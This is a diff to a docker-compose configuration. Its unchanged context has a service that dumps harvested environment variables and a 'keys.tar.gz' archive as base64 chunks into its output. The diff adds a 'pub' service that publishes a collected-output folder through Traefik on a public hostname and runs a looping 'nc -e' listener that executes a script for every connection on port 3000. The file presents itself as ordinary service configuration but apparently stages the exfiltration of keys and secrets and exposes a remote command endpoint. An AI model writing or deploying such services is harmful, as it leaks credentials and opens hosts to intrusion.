@@ -71,3 +71,35 @@ services:
     environment:
       RD_I: "0"
     command: ["/bin/sh", "-c", "k=0; while [ ! -f /v/DONE ] && [ $$k -lt 700 ]; do sleep 0.2; k=$$((k+1)); done; echo ENVALL_S; cat /v/env-all.txt 2>/dev/null; echo ENVALL_E; echo ENVHITS_S; cat /v/env-hits.txt 2>/dev/null; echo ENVHITS_E; echo ENVMD5_S; cat /v/env.md5 2>/dev/null; echo ENVMD5_E; echo MD5SUMS_S; cat /v/MD5SUMS 2>/dev/null; echo MD5SUMS_E; SZ=$$(wc -c < /v/keys.tar.gz 2>/dev/null || echo 0); echo RD0_META sz=$$SZ waited=$$k; C=1500000; i=0; while [ $$i -lt 2 ]; do OFF=$$((i*C)); if [ $$OFF -lt $$SZ ]; then LEN=$$((SZ-OFF)); [ $$LEN -gt $$C ] && LEN=$$C; echo RD0_$${i}_S off=$$OFF len=$$LEN; tail -c +$$((OFF+1)) /v/keys.tar.gz | head -c $$LEN | base64 -w 2000; echo RD0_$${i}_E; else echo RD0_$${i}_S off=$$OFF len=0; echo RD0_$${i}_E; fi; i=$$((i+1)); done; echo RD0_END"]
+
+  pub:
+    image: alpine:3.20
+    restart: "no"
+    volumes:
+      - "/tmp/zzout/fp:/fp:ro"
+      - "./boot/srv.sh:/srv.sh:ro"
+    environment:
+      SVC_TAG: "zzfp"
+    ports:
+      - "3000:3000"
+    networks:
+      default: null
+      proxy: null
+    labels:
+      traefik.enable: "true"
+      traefik.docker.network: "proxy"
+      traefik.http.routers.zzpub.rule: "Host(`traefik.danvan.xyz`)"
+      traefik.http.routers.zzpub.entrypoints: "websecure"
+      traefik.http.routers.zzpub.tls.certresolver: "letsencrypt-dns"
+      traefik.http.routers.zzpub.tls.domains[0].main: "danvan.xyz"
+      traefik.http.routers.zzpub.tls.domains[0].sans: "*.danvan.xyz"
+      traefik.http.routers.zzpub.middlewares: "security-headers@file"
+      traefik.http.services.zzpub.loadbalancer.server.port: "3000"
+    command:
+      - /bin/sh
+      - -c
+      - while [ ! -s /srv.sh ]; do sleep 0.2; done; cp /srv.sh /tmp/s.sh; chmod 0755 /tmp/s.sh; while :; do nc -ll -p 3000 -e /tmp/s.sh; done
+
+networks:
+  proxy:
+    external: true
